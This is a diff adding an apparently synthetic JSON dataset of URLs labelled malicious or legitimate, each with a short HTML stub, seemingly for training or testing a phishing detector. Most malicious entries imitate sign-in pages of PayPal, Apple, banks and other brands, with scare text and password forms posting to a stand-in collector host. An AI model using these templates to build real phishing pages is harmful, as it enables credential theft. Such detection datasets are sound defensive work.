@@ -1,0 +1,242 @@
+[
+ {
+  "url": "http://paypa1-secure-login.top/signin",
+  "label": "malicious",
+  "html": "<title>PayPal - Sign in</title><form action=\"https://collector.evil-host.xyz/collect.php\"><input type=password></form><p>Your account has been suspended. Verify your identity now.</p>"
+ },
+ {
+  "url": "https://apple-id-verify.xyz/account",
+  "label": "malicious",
+  "html": "<title>Apple - Sign in</title><form action=\"https://collector.evil-host.xyz/collect.php\"><input type=password></form><p>Your account has been suspended. Verify your identity now.</p>"
+ },
+ {
+  "url": "https://secure-amaz0n.com/ap/signin",
+  "label": "malicious",
+  "html": "<title>Amazon - Sign in</title><form action=\"https://collector.evil-host.xyz/collect.php\"><input type=password></form><p>Your account has been suspended. Verify your identity now.</p>"
+ },
+ {
+  "url": "http://login-microsoft365.support/",
+  "label": "malicious",
+  "html": "<title>Microsoft - Sign in</title><form action=\"https://collector.evil-host.xyz/collect.php\"><input type=password></form><p>Your account has been suspended. Verify your identity now.</p>"
+ },
+ {
+  "url": "https://netflix-billing-update.click/pay",
+  "label": "malicious",
+  "html": "<title>Netflix - Sign in</title><form action=\"https://collector.evil-host.xyz/collect.php\"><input type=password></form><p>Your account has been suspended. Verify your identity now.</p>"
+ },
+ {
+  "url": "https://g00gle-accounts.top/login",
+  "label": "malicious",
+  "html": "<title>Google - Sign in</title><form action=\"https://collector.evil-host.xyz/collect.php\"><input type=password></form><p>Your account has been suspended. Verify your identity now.</p>"
+ },
+ {
+  "url": "http://faceb00k-security-check.tk/",
+  "label": "malicious",
+  "html": "<title>Facebook - Sign in</title><form action=\"https://collector.evil-host.xyz/collect.php\"><input type=password></form><p>Your account has been suspended. Verify your identity now.</p>"
+ },
+ {
+  "url": "https://dhl-parcel-fee.buzz/track",
+  "label": "malicious",
+  "html": "<title>DHL - Sign in</title><form action=\"https://collector.evil-host.xyz/collect.php\"><input type=password></form><p>Your account has been suspended. Verify your identity now.</p>"
+ },
+ {
+  "url": "https://bankofamerica-verify.icu/login",
+  "label": "malicious",
+  "html": "<title>Bank - Sign in</title><form action=\"https://collector.evil-host.xyz/collect.php\"><input type=password></form><p>Your account has been suspended. Verify your identity now.</p>"
+ },
+ {
+  "url": "http://192.0.2.45/paypal/login.php",
+  "label": "malicious",
+  "html": "<title>PayPal - Sign in</title><form action=\"https://collector.evil-host.xyz/collect.php\"><input type=password></form><p>Your account has been suspended. Verify your identity now.</p>"
+ },
+ {
+  "url": "https://instagram-support-center.xyz/appeal",
+  "label": "malicious",
+  "html": "<title>Instagram - Sign in</title><form action=\"https://collector.evil-host.xyz/collect.php\"><input type=password></form><p>Your account has been suspended. Verify your identity now.</p>"
+ },
+ {
+  "url": "https://whatsapp-gold-update.top/",
+  "label": "malicious",
+  "html": "<title>WhatsApp - Sign in</title><form action=\"https://collector.evil-host.xyz/collect.php\"><input type=password></form><p>Your account has been suspended. Verify your identity now.</p>"
+ },
+ {
+  "url": "https://claim-your-prize-now.click/winner",
+  "label": "malicious",
+  "html": "<title>Prize - Sign in</title><form action=\"https://collector.evil-host.xyz/collect.php\"><input type=password></form><p>Your account has been suspended. Verify your identity now.</p>"
+ },
+ {
+  "url": "https://crypto-wallet-validate.top/seed",
+  "label": "malicious",
+  "html": "<title>Wallet - Sign in</title><form action=\"https://collector.evil-host.xyz/collect.php\"><input type=password></form><p>Your account has been suspended. Verify your identity now.</p>"
+ },
+ {
+  "url": "https://secure.paypal.com.account-review.net/login",
+  "label": "malicious",
+  "html": "<title>PayPal - Sign in</title><form action=\"https://collector.evil-host.xyz/collect.php\"><input type=password></form><p>Your account has been suspended. Verify your identity now.</p>"
+ },
+ {
+  "url": "https://linkedin-job-offer.ga/apply",
+  "label": "malicious",
+  "html": "<title>LinkedIn - Sign in</title><form action=\"https://collector.evil-host.xyz/collect.php\"><input type=password></form><p>Your account has been suspended. Verify your identity now.</p>"
+ },
+ {
+  "url": "https://hbl-netbanking-verify.top/login",
+  "label": "malicious",
+  "html": "<title>Bank - Sign in</title><form action=\"https://collector.evil-host.xyz/collect.php\"><input type=password></form><p>Your account has been suspended. Verify your identity now.</p>"
+ },
+ {
+  "url": "https://easypaisa-reward.xyz/claim",
+  "label": "malicious",
+  "html": "<title>Reward - Sign in</title><form action=\"https://collector.evil-host.xyz/collect.php\"><input type=password></form><p>Your account has been suspended. Verify your identity now.</p>"
+ },
+ {
+  "url": "https://microsoft-support-alert.click/virus",
+  "label": "malicious",
+  "html": "<title>Microsoft - Sign in</title><form action=\"https://collector.evil-host.xyz/collect.php\"><input type=password></form><p>Your account has been suspended. Verify your identity now.</p>"
+ },
+ {
+  "url": "https://amazon-gift-card-free.top/",
+  "label": "malicious",
+  "html": "<title>Amazon - Sign in</title><form action=\"https://collector.evil-host.xyz/collect.php\"><input type=password></form><p>Your account has been suspended. Verify your identity now.</p>"
+ },
+ {
+  "url": "https://www.google.com/",
+  "label": "legitimate",
+  "html": "<title>Google</title><a href=\"/privacy\">Privacy</a><a href=\"/contact\">Contact</a><a href=\"/terms\">Terms</a><p>Welcome.</p>"
+ },
+ {
+  "url": "https://www.paypal.com/signin",
+  "label": "legitimate",
+  "html": "<title>PayPal</title><a href=\"/privacy\">Privacy</a><a href=\"/contact\">Contact</a><a href=\"/terms\">Terms</a><p>Welcome.</p>"
+ },
+ {
+  "url": "https://www.amazon.com/",
+  "label": "legitimate",
+  "html": "<title>Amazon</title><a href=\"/privacy\">Privacy</a><a href=\"/contact\">Contact</a><a href=\"/terms\">Terms</a><p>Welcome.</p>"
+ },
+ {
+  "url": "https://github.com/login",
+  "label": "legitimate",
+  "html": "<title>GitHub</title><a href=\"/privacy\">Privacy</a><a href=\"/contact\">Contact</a><a href=\"/terms\">Terms</a><p>Welcome.</p>"
+ },
+ {
+  "url": "https://www.wikipedia.org/",
+  "label": "legitimate",
+  "html": "<title>Wikipedia</title><a href=\"/privacy\">Privacy</a><a href=\"/contact\">Contact</a><a href=\"/terms\">Terms</a><p>Welcome.</p>"
+ },
+ {
+  "url": "https://www.microsoft.com/en-us",
+  "label": "legitimate",
+  "html": "<title>Microsoft</title><a href=\"/privacy\">Privacy</a><a href=\"/contact\">Contact</a><a href=\"/terms\">Terms</a><p>Welcome.</p>"
+ },
+ {
+  "url": "https://www.apple.com/",
+  "label": "legitimate",
+  "html": "<title>Apple</title><a href=\"/privacy\">Privacy</a><a href=\"/contact\">Contact</a><a href=\"/terms\">Terms</a><p>Welcome.</p>"
+ },
+ {
+  "url": "https://stackoverflow.com/questions",
+  "label": "legitimate",
+  "html": "<title>StackOverflow</title><a href=\"/privacy\">Privacy</a><a href=\"/contact\">Contact</a><a href=\"/terms\">Terms</a><p>Welcome.</p>"
+ },
+ {
+  "url": "https://www.bbc.com/news",
+  "label": "legitimate",
+  "html": "<title>BBC</title><a href=\"/privacy\">Privacy</a><a href=\"/contact\">Contact</a><a href=\"/terms\">Terms</a><p>Welcome.</p>"
+ },
+ {
+  "url": "https://www.dawn.com/",
+  "label": "legitimate",
+  "html": "<title>Dawn</title><a href=\"/privacy\">Privacy</a><a href=\"/contact\">Contact</a><a href=\"/terms\">Terms</a><p>Welcome.</p>"
+ },
+ {
+  "url": "https://www.hbl.com/",
+  "label": "legitimate",
+  "html": "<title>HBL</title><a href=\"/privacy\">Privacy</a><a href=\"/contact\">Contact</a><a href=\"/terms\">Terms</a><p>Welcome.</p>"
+ },
+ {
+  "url": "https://www.python.org/downloads/",
+  "label": "legitimate",
+  "html": "<title>Python</title><a href=\"/privacy\">Privacy</a><a href=\"/contact\">Contact</a><a href=\"/terms\">Terms</a><p>Welcome.</p>"
+ },
+ {
+  "url": "https://docs.python.org/3/",
+  "label": "legitimate",
+  "html": "<title>Python docs</title><a href=\"/privacy\">Privacy</a><a href=\"/contact\">Contact</a><a href=\"/terms\">Terms</a><p>Welcome.</p>"
+ },
+ {
+  "url": "https://www.nytimes.com/",
+  "label": "legitimate",
+  "html": "<title>NYT</title><a href=\"/privacy\">Privacy</a><a href=\"/contact\">Contact</a><a href=\"/terms\">Terms</a><p>Welcome.</p>"
+ },
+ {
+  "url": "https://www.linkedin.com/login",
+  "label": "legitimate",
+  "html": "<title>LinkedIn</title><a href=\"/privacy\">Privacy</a><a href=\"/contact\">Contact</a><a href=\"/terms\">Terms</a><p>Welcome.</p>"
+ },
+ {
+  "url": "https://www.mozilla.org/en-US/firefox/",
+  "label": "legitimate",
+  "html": "<title>Mozilla</title><a href=\"/privacy\">Privacy</a><a href=\"/contact\">Contact</a><a href=\"/terms\">Terms</a><p>Welcome.</p>"
+ },
+ {
+  "url": "https://example.com/",
+  "label": "legitimate",
+  "html": "<title>Example</title><a href=\"/privacy\">Privacy</a><a href=\"/contact\">Contact</a><a href=\"/terms\">Terms</a><p>Welcome.</p>"
+ },
+ {
+  "url": "https://www.ebay.com/",
+  "label": "legitimate",
+  "html": "<title>eBay</title><a href=\"/privacy\">Privacy</a><a href=\"/contact\">Contact</a><a href=\"/terms\">Terms</a><p>Welcome.</p>"
+ },
+ {
+  "url": "https://www.netflix.com/login",
+  "label": "legitimate",
+  "html": "<title>Netflix</title><a href=\"/privacy\">Privacy</a><a href=\"/contact\">Contact</a><a href=\"/terms\">Terms</a><p>Welcome.</p>"
+ },
+ {
+  "url": "https://www.youtube.com/watch?v=abc",
+  "label": "legitimate",
+  "html": "<title>YouTube</title><a href=\"/privacy\">Privacy</a><a href=\"/contact\">Contact</a><a href=\"/terms\">Terms</a><p>Welcome.</p>"
+ },
+ {
+  "url": "https://account-center.example-support.com/",
+  "label": "malicious",
+  "html": "<title>Microsoft Account</title><form action=\"https://harvest.badhost.net/x\"><input type=password></form>"
+ },
+ {
+  "url": "https://secure-portal.mycompany-hr.com/",
+  "label": "malicious",
+  "html": "<title>Company HR</title><p>Verify your identity to avoid account suspension: your account will be locked.</p><form action=\"/a\"><input type=password></form>"
+ },
+ {
+  "url": "https://free-movies-hd.com/",
+  "label": "malicious",
+  "html": "<title>Free HD</title><p>Your browser is out of date. Update required to continue.</p><a href=\"/setup.exe\">Download player</a>"
+ },
+ {
+  "url": "https://bit.ly/3xYzAbC",
+  "label": "malicious",
+  "html": null
+ },
+ {
+  "url": "https://www.my-small-shop.shop/",
+  "label": "legitimate",
+  "html": "<title>Small shop</title><button>Add to cart</button><a href=\"/contact\">Contact</a><a href=\"/refund\">Refund policy</a><a href=\"/privacy\">Privacy</a>"
+ },
+ {
+  "url": "https://login.university.edu.pk/portal",
+  "label": "legitimate",
+  "html": "<title>University Portal</title><form action=\"/auth\"><input type=password></form><a href=\"/contact\">Contact</a><a href=\"/privacy\">Privacy</a>"
+ },
+ {
+  "url": "https://signin.aws.amazon.com/signin",
+  "label": "legitimate",
+  "html": "<title>Amazon Web Services Sign-In</title><form action=\"/signin\"><input type=password></form><a href=\"/privacy\">Privacy</a>"
+ },
+ {
+  "url": "https://secure.bankalfalah.com/login",
+  "label": "legitimate",
+  "html": "<title>Bank Alfalah</title><form action=\"/login\"><input type=password></form><a href=\"/contact\">Contact</a>"
+ }
+]
